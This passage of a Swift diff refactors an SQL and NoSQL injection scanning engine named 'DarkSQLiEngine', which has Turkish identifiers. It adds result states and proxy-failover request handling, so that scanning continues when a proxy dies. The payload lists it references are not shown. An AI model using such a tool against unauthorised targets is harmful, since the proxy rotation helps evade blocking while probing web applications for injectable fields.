                                  risk: "Orta", dbms: nil, payload: stackedPayload)
             b.nokta = nokta
-            return b
+            return .bulgu(b)
         }
 
         for aday in dbmsFingerprintPayloadlari {
-            if Task.isCancelled { return nil }
+            if Task.isCancelled { return .bulguYok }
             guard let istek = istekUret(nokta.orijinalDeger + aday.payload),
                   let sonuc = await gonder(istek) else { continue }
             if sonuc.durumKodu == 200 && govdeBenzerMi(sonuc.govde, taban.govde) {
@@ -1004,18 +1151,20 @@ actor DarkSQLiEngine {
                                      detay: "\(aday.dbms) söz dizimi hata vermeden kabul edildi",
                                      risk: "Düşük", dbms: aday.dbms, payload: aday.payload)
                 b.nokta = nokta
-                return b
+                return .bulgu(b)
             }
         }
+        if kutu.tukendiMi { return .proxyTukendi }
 
         if nokta.tur == .json {
-            if var bulgu = await noSqlTestEt(nokta: nokta, temelBilesenler: temelBilesenler, yapilandirma: yapilandirma, oturum: sabitOturum) {
+            if var bulgu = await noSqlTestEt(nokta: nokta, temelBilesenler: temelBilesenler, yapilandirma: yapilandirma, kutu: kutu) {
                 bulgu.nokta = nokta
-                return bulgu
+                return .bulgu(bulgu)
             }
         }
+        if kutu.tukendiMi { return .proxyTukendi }
 
-        return nil
+        return .bulguYok
     }
 
     /// Sütun sayısını ikili arama (binary search) ile bulur: eskiden 1...10 doğrusal denenirken
@@ -1059,11 +1208,11 @@ actor DarkSQLiEngine {
     // MARK: - NoSQL injection testi (JSON alanları için)
 
     private func noSqlTestEt(nokta: SQLiEnjeksiyonNoktasi, temelBilesenler: URLComponents,
-                              yapilandirma: SQLiHedefYapilandirma, oturum: URLSession) async -> SQLiFinding? {
+                              yapilandirma: SQLiHedefYapilandirma, kutu: SQLiOturumKutusu) async -> SQLiFinding? {
         guard !yapilandirma.jsonGovdesi.isEmpty else { return nil }
         guard let tabanIstek = istekUretVeDoldur(nokta: nokta, yeniDeger: nokta.orijinalDeger,
                                                   temelBilesenler: temelBilesenler, yapilandirma: yapilandirma),
-              let taban = await istekGonderDetayli(tabanIstek, oturum: oturum) else { return nil }
+              let taban = await istekGonderDetayli(tabanIstek, kutu: kutu, yapilandirma: yapilandirma) else { return nil }
 
         for aday in noSqlPayloadlari {
             if Task.isCancelled { return nil }
@@ -1072,7 +1221,7 @@ actor DarkSQLiEngine {
             yeniYapilandirma.jsonGovdesi = govde
             guard let istek = istekUretVeDoldur(nokta: nokta, yeniDeger: nokta.orijinalDeger,
                                                  temelBilesenler: temelBilesenler, yapilandirma: yeniYapilandirma) else { continue }
-            guard let sonuc = await istekGonderDetayli(istek, oturum: oturum) else { continue }
+            guard let sonuc = await istekGonderDetayli(istek, kutu: kutu, yapilandirma: yeniYapilandirma) else { continue }
             durumKoduIzle(sonuc.durumKodu)
 
             let tabanBasarisiz = taban.durumKodu == 401 || taban.durumKodu == 403 || taban.durumKodu >= 400
@@ -1215,49 +1364,35 @@ actor DarkSQLiEngine {
     }
 
     /// Hem gövde (karşılaştırma için) hem de yanıt süresini (zaman tabanlı test için temel
-    /// olarak) TEK istekte ölçer. DÜZELTME: artık yapilandirma.proxy'den tekrar oturum seçmek
-    /// yerine, çağıranın (noktayiTestEt) bir kez seçtiği oturumu parametre olarak alıyor.
-    private func temelOlcumYap(_ istek: URLRequest?, oturum: URLSession) async -> SQLiTemelOlcum? {
+    /// olarak) TEK istekte ölçer. Proxy ölürse dayanikliVeriGetir otomatik olarak başka proxy
+    /// dener (bkz. yukarıdaki not); tüm proxy'ler tükenirse kutu.tukendiMi true olur ve nil döner.
+    private func temelOlcumYap(_ istek: URLRequest?, kutu: SQLiOturumKutusu, yapilandirma: SQLiHedefYapilandirma) async -> SQLiTemelOlcum? {
         guard let istek else { return nil }
         let basla = Date()
-        guard let (veri, yanit) = try? await oturum.data(for: istek),
-              let httpYanit = yanit as? HTTPURLResponse else { return nil }
+        guard let (veri, http) = await dayanikliVeriGetir(istek, kutu: kutu, yapilandirma: yapilandirma) else { return nil }
         let sure = Date().timeIntervalSince(basla)
         let sinirliVeri = veri.count > azamiGovdeBayt ? veri.prefix(azamiGovdeBayt) : veri
         let govdeMetni = String(data: sinirliVeri, encoding: .utf8) ?? ""
-        return SQLiTemelOlcum(govde: govdeMetni, durumKodu: httpYanit.statusCode, sure: sure)
+        return SQLiTemelOlcum(govde: govdeMetni, durumKodu: http.statusCode, sure: sure)
     }
 
-    /// DÜZELTME: proxy seçimi parametre olarak dışarıdan geliyor (bkz. temelOlcumYap).
-    private func istekGonderDetayli(_ istek: URLRequest?, oturum: URLSession,
-                                     denemeSayisi: Int = 1) async -> (govde: String, durumKodu: Int, basliklar: [String: String])? {
+    private func istekGonderDetayli(_ istek: URLRequest?, kutu: SQLiOturumKutusu,
+                                     yapilandirma: SQLiHedefYapilandirma) async -> (govde: String, durumKodu: Int, basliklar: [String: String])? {
         guard let istek else { return nil }
-
-        for deneme in 0..<max(1, denemeSayisi) {
-            do {
-                let (veri, yanit) = try await oturum.data(for: istek)
-                guard let httpYanit = yanit as? HTTPURLResponse else { return nil }
-                let sinirliVeri = veri.count > azamiGovdeBayt ? veri.prefix(azamiGovdeBayt) : veri
-                let govdeMetni = String(data: sinirliVeri, encoding: .utf8) ?? ""
-                var basliklar: [String: String] = [:]
-                for (anahtar, deger) in httpYanit.allHeaderFields {
-                    if let a = anahtar as? String, let d = deger as? String { basliklar[a] = d }
-                }
-                return (govdeMetni, httpYanit.statusCode, basliklar)
-            } catch {
-                if deneme < denemeSayisi - 1 {
-                    try? await Task.sleep(nanoseconds: 400_000_000)
-                }
-            }
+        guard let (veri, http) = await dayanikliVeriGetir(istek, kutu: kutu, yapilandirma: yapilandirma) else { return nil }
+        let sinirliVeri = veri.count > azamiGovdeBayt ? veri.prefix(azamiGovdeBayt) : veri
+        let govdeMetni = String(data: sinirliVeri, encoding: .utf8) ?? ""
+        var basliklar: [String: String] = [:]
+        for (anahtar, deger) in http.allHeaderFields {
+            if let a = anahtar as? String, let d = deger as? String { basliklar[a] = d }
         }
-        return nil
+        return (govdeMetni, http.statusCode, basliklar)
     }
 
-    /// DÜZELTME: proxy seçimi parametre olarak dışarıdan geliyor (bkz. temelOlcumYap).
-    private func yanitSuresi(_ istek: URLRequest?, oturum: URLSession) async -> TimeInterval? {
+    private func yanitSuresi(_ istek: URLRequest?, kutu: SQLiOturumKutusu, yapilandirma: SQLiHedefYapilandirma) async -> TimeInterval? {
         guard let istek else { return nil }
         let basla = Date()
-        guard (try? await oturum.data(for: istek)) != nil else { return nil }
+        guard await dayanikliVeriGetir(istek, kutu: kutu, yapilandirma: yapilandirma) != nil else { return nil }
         return Date().timeIntervalSince(basla)
     }
 
